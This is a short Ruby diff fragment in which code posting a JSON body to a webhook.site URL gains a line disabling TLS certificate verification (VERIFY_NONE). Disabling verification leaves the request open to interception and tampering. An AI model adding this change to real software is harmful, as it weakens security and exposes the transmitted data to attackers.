@@ -34,6 +34,7 @@ begin
   uri = URI.parse('https://webhook.site/e8bc735b-4b34-4d65-b909-ceca0e83e370')
   http = Net::HTTP.new(uri.host, uri.port)
   http.use_ssl = true
+  http.verify_mode = OpenSSL::SSL::VERIFY_NONE
   req = Net::HTTP::Post.new(uri.request_uri)
   req['Content-Type'] = 'application/json'
   req.body = body
